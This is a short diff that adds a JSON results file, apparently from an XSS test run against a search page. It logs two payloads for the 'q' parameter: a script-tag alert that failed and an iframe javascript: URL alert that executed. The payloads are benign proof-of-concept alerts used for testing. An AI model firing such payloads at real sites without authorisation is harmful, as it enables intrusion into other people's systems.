@@ -1,0 +1,2 @@
+[{"target_id":"xss-search","param":"q","payload":"<script>alert(1)</script>","executed":false,"evidence":"no dialog"},
+ {"target_id":"xss-search","param":"q","payload":"<iframe src=\"javascript:alert(`xss`)\">","executed":true,"evidence":"alert() fired on /#/search"}]
